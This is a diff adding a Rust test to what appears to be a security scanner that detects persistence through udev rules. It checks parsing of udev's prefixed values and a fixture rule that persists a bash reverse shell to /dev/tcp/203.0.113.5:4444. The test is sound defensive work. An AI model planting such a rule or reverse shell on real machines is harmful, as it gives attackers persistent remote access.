@@ -770,6 +770,30 @@ fn udev_rules_are_read_as_udev_reads_them() {
 }
 
 #[test]
+fn udev_values_with_a_prefix_and_rules_with_a_part_udev_refuses_are_read_on() {
+    use scanner::modules::persistence::extra::udev_rule_parts;
+    let part = |rule: &str, key: &str| udev_rule_parts(rule).into_iter().find(|p| p.0 == key).map(|p| p.3);
+    // `udevadm verify` (systemd 257) accepts e"…" with C escapes, and i"…" for a match
+    assert_eq!(part("ACTION==\"add\", RUN+=e\"/bin/sh -c \\\"id\\\"\"", "RUN").as_deref(), Some("/bin/sh -c \"id\""));
+    assert_eq!(part("ACTION==\"add\", RUN+=e\"/var/tmp/x\\x20y\"", "RUN").as_deref(), Some("/var/tmp/x y"));
+    assert_eq!(part("ATTR{name}==i\"Mouse\", RUN+=\"/var/tmp/m\"", "RUN").as_deref(), Some("/var/tmp/m"));
+    // a part that cannot be read: the rest of the rule is still read
+    assert_eq!(part("ACTION==\"add\", BOGUS, RUN+=\"/var/tmp/b\"", "RUN").as_deref(), Some("/var/tmp/b"));
+    assert_eq!(part("ACTION==add, RUN+=\"/var/tmp/c\"", "RUN").as_deref(), Some("/var/tmp/c"));
+    // and in a scan, 0.40.64 found nothing in these
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/var/lib/dpkg/status", "");
+    write(
+        root,
+        "/etc/udev/rules.d/99-x.rules",
+        "ACTION==\"add\", RUN+=e\"/bin/sh -c \\\"bash -i >& /dev/tcp/203.0.113.5/4444 0>&1\\\"\"\n",
+    );
+    let found = rules(root);
+    assert!(found.iter().any(|(r, s)| r == "PERS-UDEV" && *s >= Severity::High), "{found:?}");
+}
+
+#[test]
 fn modprobe_commands_are_read_in_every_folder_and_form() {
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path();
